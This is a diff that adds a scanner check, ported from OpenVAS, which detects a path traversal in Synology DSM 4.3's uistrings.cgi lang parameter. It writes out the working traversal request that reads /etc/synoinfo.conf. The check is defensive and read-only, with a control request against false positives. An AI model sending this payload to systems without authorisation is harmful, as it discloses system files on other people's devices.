@@ -1,0 +1,98 @@
+# Synology DiskStation Manager (DSM) uistrings.cgi lang parameter path traversal
+#
+# /scripts/uistrings.cgi of DSM 4.3 builds opens the file named by the lang parameter without removing "../"
+# sequences (the leading dot and the run of slashes defeat the filter), so system files can be read.
+#
+# Detection (benign real-exploitation proof, QoD 75): GET
+#   /scripts/uistrings.cgi?lang=.<88 slashes>../../../../../etc/synoinfo.conf
+# sent verbatim with tcp_connect (HTTP clients normalise the path); the body must carry the configuration key
+# secure_admin_port at the start of a line. Control: the same traversal through a random absent directory
+# (still ending in etc/synoinfo.conf) must NOT return it, so blanket responders and honeypots keyed on the file
+# name are not reported. The file body is never put in the finding. Read-only.
+#
+# The same advisory also names an XSS and a command injection; they are not probed here.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_synology_dsm_mult_vulns_09_13.nasl (GPL-2.0-only).
+# Improvement over the NASL: an absent-directory control and a line-anchored match.
+uid: 3a644306-f913-44a8-a14b-dcf09a1047c1
+name: "Synology DiskStation Manager uistrings.cgi lang parameter file disclosure"
+description: |
+  Tests Synology DiskStation Manager (DSM 4.3) for the path traversal in the lang parameter of
+  /scripts/uistrings.cgi, which opens the named file without removing ../ sequences.
+
+  The feed requests uistrings.cgi with a lang value made of a dot, a long run of slashes and ../ steps leading
+  to /etc/synoinfo.conf, sent verbatim so the path is not normalised, and requires the secure_admin_port setting
+  of that configuration file in the reply. The same request through a random absent directory must not return it, so a
+  server that answers every request alike is not reported. Only the presence of the setting is checked; the file
+  content is not recorded.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [synology, dsm, nas, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/62355"
+  # OpenVAS/Greenbone NASL 2013/gb_synology_dsm_mult_vulns_09_13.nasl (GPL-2.0-only)
+
+steps:
+  - id: tok
+    action: script
+    code: 'rand_hex(6)'
+    store_as: tok
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /scripts/uistrings.cgi?lang=.////////////////////////////////////////////////////////////////////////////////////////../../../../../etc/synoinfo.conf HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: probe
+
+  - id: probe-check
+    action: script
+    code: |
+      let b = if type_of(probe.banner) == "string" { probe.banner } else { "" };
+      probe.connected == true && ereg("^HTTP/1\\.[01] 200", b) && ereg("(?m)^secure_admin_port=", b)
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /scripts/uistrings.cgi?lang=.////////////////////////////////////////////////////////////////////////////////////////../../../../../noctis-absent-{{tok}}/etc/synoinfo.conf HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    condition: "hit"
+    timeout_secs: 10
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctrl.banner) == "string" { ctrl.banner } else { "" };
+      hit && ctrl.connected == true && !ereg("(?m)^secure_admin_port=", b)
+    store_as: ok
+
+  - id: report
+    action: match
+    source: ok
+    pattern: "^true$"
+    condition: "ok"
+    on_match:
+      finding:
+        title: "Synology DSM uistrings.cgi lang parameter file disclosure"
+        description: "The lang parameter of /scripts/uistrings.cgi was traversed to /etc/synoinfo.conf and the reply carried its secure_admin_port setting, while the same request through an absent directory did not: arbitrary files readable by the web service can be disclosed."
+        remediation: "Update DiskStation Manager to a release that validates the lang parameter, and do not expose the DSM web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /scripts/uistrings.cgi?lang=.///...//../../../../../etc/synoinfo.conf returned the secure_admin_port setting of /etc/synoinfo.conf; the same request through an absent directory did not"
+      stop: true
